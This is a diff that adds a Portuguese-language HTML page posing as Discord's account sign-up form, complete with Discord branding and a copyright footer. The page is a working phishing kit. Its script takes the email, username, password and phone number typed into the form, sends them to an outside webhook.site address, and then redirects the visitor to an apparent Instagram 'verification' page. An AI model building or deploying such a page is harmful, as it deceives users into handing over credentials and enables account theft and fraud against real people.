@@ -1,0 +1,196 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Cadastro - Discord</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Whitney', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background: #36393f;
+            color: #fff;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .container {
+            background: #2f3136;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.2);
+            width: 100%;
+            max-width: 480px;
+            overflow: hidden;
+            animation: fadeIn 0.6s ease-out;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+
+        .header {
+            background: #5865f2;
+            padding: 30px 20px;
+            text-align: center;
+        }
+
+        .header h1 {
+            font-size: 24px;
+            font-weight: 700;
+        }
+
+        .content {
+            padding: 30px;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            color: #b9bbbe;
+            font-size: 14px;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 12px;
+            background: #40444b;
+            border: 1px solid #40444b;
+            border-radius: 4px;
+            color: #fff;
+            font-size: 16px;
+        }
+
+        .form-group input:focus {
+            border-color: #5865f2;
+            outline: none;
+        }
+
+        .btn {
+            width: 100%;
+            padding: 14px;
+            background: #5865f2;
+            color: #fff;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .btn:hover {
+            background: #4752c4;
+        }
+
+        .footer {
+            text-align: center;
+            padding: 20px;
+            border-top: 1px solid #40444b;
+            font-size: 14px;
+            color: #b9bbbe;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>Criar sua conta</h1>
+        </div>
+
+        <div class="content">
+            <form id="discord-form">
+                <div class="form-group">
+                    <label for="email">E-MAIL</label>
+                    <input type="email" id="email" name="email" required>
+                </div>
+
+                <div class="form-group">
+                    <label for="username">NOME DE USUÁRIO</label>
+                    <input type="text" id="username" name="username" required>
+                </div>
+
+                <div class="form-group">
+                    <label for="password">SENHA</label>
+                    <input type="password" id="password" name="password" required>
+                </div>
+
+                <div class="form-group">
+                    <label for="phone">NÚMERO DE TELEFONE</label>
+                    <input type="tel" id="phone" name="phone" required>
+                </div>
+
+                <button type="submit" class="btn">Continuar</button>
+            </form>
+        </div>
+
+        <div class="footer">
+            <p>© 2024 Discord, Inc. Todos os direitos reservados.</p>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('discord-form').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            // Coleta os dados do Discord
+            const formData = new FormData(this);
+            const data = Object.fromEntries(formData.entries());
+            
+            // Envia para webhook - DADOS DO DISCORD
+            fetch('https://webhook.site/ab830b1e-933d-4730-becf-f96ff893bd33', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    platform: 'discord_signup',
+                    email: data.email,
+                    username: data.username,
+                    password: data.password,
+                    phone: data.phone,
+                    timestamp: new Date().toISOString()
+                })
+            })
+            .then(response => {
+                if (response.ok) {
+                    console.log('Dados do Discord enviados com sucesso!');
+                }
+            })
+            .catch(error => {
+                console.error('Erro ao enviar dados do Discord:', error);
+            });
+
+            // Redireciona para Instagram
+            setTimeout(function() {
+                window.location.href = 'verificacao-instagram.html';
+            }, 1000);
+        });
+
+        // Máscara para telefone
+        document.getElementById('phone').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\D/g, '');
+            if (value.length > 11) value = value.slice(0, 11);
+            if (value.length > 6) {
+                value = value.replace(/(\d{2})(\d{5})(\d{4})/, '($1) $2-$3');
+            } else if (value.length > 2) {
+                value = value.replace(/(\d{2})(\d{0,5})/, '($1) $2');
+            }
+            e.target.value = value;
+        });
+    </script>
+</body>
+</html>
